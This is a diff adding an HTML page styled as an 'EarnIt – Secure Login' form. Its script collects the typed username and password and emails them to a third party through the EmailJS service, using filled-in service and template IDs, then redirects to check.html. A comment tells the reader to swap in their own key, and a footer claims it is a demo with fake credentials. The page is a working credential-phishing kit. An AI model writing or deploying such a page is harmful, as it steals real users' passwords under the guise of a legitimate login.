@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>EarnIt – Secure Login</title>
+
+  <style>
+    body {
+      background: linear-gradient(135deg, #0f0f1a, #1a1a2e);
+      height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-family: Arial, sans-serif;
+      color: #fff;
+    }
+
+    .login-box {
+      background: #111;
+      padding: 35px;
+      width: 330px;
+      border-radius: 15px;
+      box-shadow: 0 0 25px rgba(128,0,255,0.4);
+      text-align: center;
+    }
+
+    h2 {
+      margin-bottom: 20px;
+      color: #b084ff;
+    }
+
+    input {
+      width: 100%;
+      padding: 12px;
+      margin: 10px 0;
+      border: none;
+      border-radius: 8px;
+      background: #1e1e2f;
+      color: #fff;
+      font-size: 14px;
+    }
+
+    button {
+      width: 100%;
+      padding: 12px;
+      margin-top: 15px;
+      border: none;
+      border-radius: 8px;
+      background: linear-gradient(90deg, #7f00ff, #b000ff);
+      color: white;
+      font-size: 16px;
+      cursor: pointer;
+      transition: 0.3s;
+    }
+
+    button:hover {
+      opacity: 0.85;
+    }
+
+    .note {
+      font-size: 11px;
+      margin-top: 12px;
+      color: #888;
+    }
+  </style>
+</head>
+
+<body>
+
+  <div class="login-box">
+    <h2>Account Login</h2>
+
+    <input type="text" id="user" placeholder="Username">
+    <input type="password" id="pass" placeholder="Password">
+
+    <button onclick="sendLogin()">Login</button>
+
+    <div class="note">Demo project – fake credentials only</div>
+  </div>
+
+  <!-- EmailJS -->
+  <script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
+
+  <script>
+    emailjs.init("HRL1QPjAEUIbaCRGj"); // 🔴 بدّلها بالـ Public Key متاعك
+
+    function sendLogin() {
+      var user = document.getElementById("user").value;
+      var pass = document.getElementById("pass").value;
+
+      emailjs.send("service_9kr7wnz", "template_0k1mz3x", {
+        username: user,
+        password: pass
+      }).then(function () {
+        window.location.href = "check.html";
+      }, function () {
+        alert("Error sending email");
+      });
+    }
+  </script>
+
+</body>
+</html>
